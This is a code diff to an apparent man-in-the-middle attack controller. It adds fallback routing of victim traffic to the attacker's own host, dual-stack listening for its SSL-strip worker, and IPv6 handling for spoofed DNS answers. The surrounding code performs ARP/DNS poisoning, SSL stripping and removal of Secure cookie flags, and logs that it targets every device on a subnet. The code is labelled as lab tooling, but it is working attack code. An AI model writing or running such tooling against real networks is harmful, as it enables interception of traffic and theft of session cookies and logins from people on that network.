@@ -232,6 +232,12 @@ class AttackController:
     def mode(self) -> str:
         return "discovered"
 
+    @property
+    def attack_ip(self) -> str:
+        if self.config.lab.vps_ip:
+            return self.config.lab.vps_ip
+        return self.pinned.address if self.pinned else ""
+
     def start(self) -> AttackState:
         if self.state is not AttackState.PREFLIGHT:
             return self.state
@@ -386,6 +392,14 @@ class AttackController:
         self.observations.own_ips = {self.pinned.address}
         self.observations.own_macs = {self.pinned.link_mac}
         self.reporter.event(f"pinned network: {self.pinned.describe()}", "Preflight")
+        if self.pinned.ipv6_address:
+            self.reporter.warning(
+                f"IPv6 present on {self.pinned.interface} ({self.pinned.ipv6_address}): "
+                "DNS AAAA answers will point at Kali, attacker API/strip bind dual-stack; "
+                "no IPv6 NDP poisoning/forwarding is implemented, so other IPv6 traffic "
+                "can bypass the IPv4 MITM",
+                "Preflight",
+            )
         self.reporter.warning(
             "TARGETING EVERY DEVICE on "
             f"{self.pinned.subnet} (max {self.config.discovery.max_targets}). "
@@ -704,7 +718,8 @@ class AttackController:
             ),
             gateway_ip=self.pinned.gateway,
             domain=self.config.lab.domain,
-            vps_ip=self.config.lab.vps_ip,
+            vps_ip=self.attack_ip,
+            ipv6_address=self.pinned.ipv6_address,
             arp_interval_s=self.config.lab.arp_interval_s,
         )
         return ArpDnsWorker(params, self.clock, on_observation=self._on_observation)
@@ -718,9 +733,11 @@ class AttackController:
                 "cannot start ssl_strip worker without a pinned network"
             )
         params = StripParams(
+            listen_host="::" if self.pinned.ipv6_address else "0.0.0.0",
             listen_port=self.config.lab.ssl_strip_listen_port,
             target_host=self.config.lab.domain,
-            upstream_host=self.config.lab.vps_ip,
+            upstream_host=self.attack_ip,
+            upstream_port=self.config.lab.ssl_strip_upstream_port,
             upstream_tls=self.config.lab.ssl_strip_upstream_tls,
             verify_upstream=self.config.lab.ssl_strip_verify_upstream,
             strip_secure_cookie=self.config.lab.ssl_strip_secure_cookie,
